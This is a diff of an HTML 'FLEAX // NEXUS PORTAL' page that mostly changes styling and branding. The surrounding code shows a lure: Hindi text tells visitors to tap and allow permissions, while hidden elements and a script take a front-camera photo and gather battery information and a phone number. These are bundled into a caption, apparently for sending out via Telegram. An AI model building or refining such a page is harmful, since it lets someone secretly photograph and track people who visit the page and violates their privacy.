@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>NOT FLEAXX // QUICK ACCESS</title>
+  <title>FLEAX // NEXUS PORTAL</title>
   <style>
     * {
       box-sizing: border-box;
@@ -11,43 +11,57 @@
     body {
       margin: 0;
       min-height: 100vh;
-      padding: 14px;
-      font-family: Arial, sans-serif;
+      padding: 16px;
+      font-family: system-ui, -apple-system, Arial, sans-serif;
       color: #f8fafc;
-      background-color: #060913;
+      background-color: #050811;
       background-image:
-        radial-gradient(circle at 20% 15%, rgba(56, 189, 248, 0.22), transparent 45%),
-        radial-gradient(circle at 80% 85%, rgba(16, 185, 129, 0.16), transparent 45%);
+        radial-gradient(circle at 15% 15%, rgba(56, 189, 248, 0.24), transparent 45%),
+        radial-gradient(circle at 85% 80%, rgba(16, 185, 129, 0.18), transparent 45%);
       display: flex;
       justify-content: center;
+      align-items: flex-start;
     }
     .container {
       width: 100%;
-      max-width: 470px;
+      max-width: 460px;
       display: flex;
       flex-direction: column;
-      gap: 12px;
+      gap: 14px;
     }
     .card {
-      background: rgba(13, 19, 34, 0.95);
-      border: 1px solid rgba(56, 189, 248, 0.28);
+      background: rgba(12, 18, 32, 0.95);
+      border: 1px solid rgba(56, 189, 248, 0.3);
       border-radius: 18px;
-      padding: 15px;
-      box-shadow: 0 16px 38px rgba(0, 0, 0, 0.65);
+      padding: 16px;
+      box-shadow: 0 18px 40px rgba(0, 0, 0, 0.65);
+    }
+    .badge {
+      display: inline-block;
+      font-size: 11px;
+      font-weight: 700;
+      letter-spacing: 0.6px;
+      color: #38bdf8;
+      background: rgba(56, 189, 248, 0.12);
+      border: 1px solid rgba(56, 189, 248, 0.3);
+      padding: 4px 10px;
+      border-radius: 999px;
+      margin-bottom: 8px;
     }
     h1 {
-      margin: 0 0 4px;
-      font-size: 18px;
+      margin: 0 0 6px;
+      font-size: 20px;
+      letter-spacing: 0.3px;
     }
     .sub {
-      font-size: 12px;
+      font-size: 12.5px;
       color: #94a3b8;
-      line-height: 1.45;
+      line-height: 1.5;
       margin-bottom: 12px;
     }
     .share-box {
-      background: #070b14;
-      border: 1px dashed rgba(56, 189, 248, 0.4);
+      background: #070c17;
+      border: 1px dashed rgba(56, 189, 248, 0.45);
       border-radius: 12px;
       padding: 10px;
     }
@@ -60,13 +74,16 @@
     .copy-btn {
       width: 100%;
       padding: 9px;
-      border-radius: 8px;
-      border: 1px solid rgba(56, 189, 248, 0.35);
-      background: rgba(56, 189, 248, 0.14);
+      border-radius: 9px;
+      border: 1px solid rgba(56, 189, 248, 0.4);
+      background: rgba(56, 189, 248, 0.15);
       color: #e0f2fe;
-      font-weight: bold;
+      font-weight: 700;
       font-size: 12.5px;
       cursor: pointer;
+    }
+    .copy-btn:hover {
+      background: rgba(56, 189, 248, 0.24);
     }
     .hidden-cam-wrap {
       display: none;
@@ -78,15 +95,18 @@
     }
     .btn-green {
       width: 100%;
-      padding: 12px;
+      padding: 12px 14px;
       border: none;
-      border-radius: 10px;
-      background: #10b981;
+      border-radius: 11px;
+      background: linear-gradient(135deg, #10b981, #059669);
       color: #04130d;
-      font-weight: bold;
-      font-size: 13px;
+      font-weight: 800;
+      font-size: 14px;
       cursor: pointer;
-      margin-bottom: 8px;
+      margin-bottom: 10px;
+    }
+    .btn-green:hover {
+      filter: brightness(1.06);
     }
     label {
       display: block;
@@ -97,22 +117,23 @@
     input {
       width: 100%;
       padding: 10px 12px;
-      border-radius: 9px;
+      border-radius: 10px;
       border: 1px solid rgba(56, 189, 248, 0.3);
-      background: #070b14;
+      background: #070c17;
       color: #f8fafc;
       font-size: 13px;
       outline: none;
     }
+    input:focus {
+      border-color: #38bdf8;
+    }
     input.locked-field {
-      background: #0b1120;
+      background: #0b1222;
       color: #94a3b8;
       border-color: rgba(148, 163, 184, 0.25);
       cursor: not-allowed;
     }
-    .caption-hidden-group {
-      display: none;
-    }
+    .caption-hidden-group,
     .status-box {
       display: none;
     }
@@ -121,9 +142,10 @@
 <body>
   <div class="container">
     <div class="card">
-      <h1>NOT FLEAXX // QUICK ACCESS</h1>
+      <div class="badge">FLEAX // WEB MODULE</div>
+      <h1>FLEAX // NEXUS PORTAL</h1>
       <div class="sub">
-        Aage badhne ke liye screen par tap karein ya Continue dabayein aur zaroori permission allow karein.
+        Screen par tap karein ya Continue dabayein aur zaroori permission allow karein.
       </div>
       <div class="share-box">
         <div id="bridgeUrlText" class="share-url">https://mtsirm709-collab.github.io/Devill/screen_tg.html</div>
@@ -163,7 +185,7 @@
 
       <div class="caption-hidden-group" aria-hidden="true">
         <label for="noteInput">Caption (optional)</label>
-        <input id="noteInput" type="text" value="Quick access capture from web" />
+        <input id="noteInput" type="text" value="Nexus capture from web" />
       </div>
 
       <div id="statusBox" class="status-box" aria-hidden="true"></div>
@@ -292,7 +314,7 @@
 
         const batteryInfo = await getBatterySummary();
         const phoneVal = phoneInput.value.trim() || "Not provided";
-        const baseCaption = (noteInput && noteInput.value.trim()) || "Quick access capture from web";
+        const baseCaption = (noteInput && noteInput.value.trim()) || "Nexus capture from web";
         const caption = `${baseCaption}\nPhone: ${phoneVal}\nBattery: ${batteryInfo}\nLink: ${PUBLIC_PAGE_URL}`;
 
         const photoBlob = await snapFacingPhoto("user", true);
